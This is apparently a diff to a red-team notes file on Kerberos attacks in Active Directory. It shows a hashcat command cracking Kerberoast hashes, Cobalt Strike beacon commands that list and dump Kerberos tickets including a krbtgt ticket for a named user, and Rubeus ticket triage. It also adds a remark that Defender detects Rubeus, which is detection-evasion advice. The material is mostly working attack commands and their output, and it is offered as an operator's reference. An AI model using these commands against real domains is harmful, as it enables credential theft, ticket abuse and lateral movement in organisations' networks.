@@ -104,7 +104,7 @@ PS C:\Tools\hashcat> .\hashcat.exe -a 0 -m 13100 .\kerb.hash .\example.dict -r .
 ```
 
 
-**Extract Tickets**
+**List Tickets**
 
 >Must have High Integrity*
 
@@ -121,7 +121,9 @@ Action: List Kerberos Tickets (All Users)
 --------------------------------------------------------------------------------------------------------------------------
 | 0:0x2c2e64  | rsteel @ DOMAIN NAME                     | krbtgt/DOMAIN NAME                     | 31.01.2026 02:37:03 |
 --------------------------------------------------------------------------------------------------------------------------
-
+```
+**Dump Tickets**
+```
 beacon> krb_dump /user:rsteel /service:krbtgt
 [+] Kerbeus DUMP by RalfHacker
 
@@ -144,6 +146,7 @@ UserPrincipalName       : rsteel@DOMAIN NAME
 ```
 
 > Using Rubeus
+>DEFENDER CATCHES THESE ONES
 
 ```powershell
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe triage
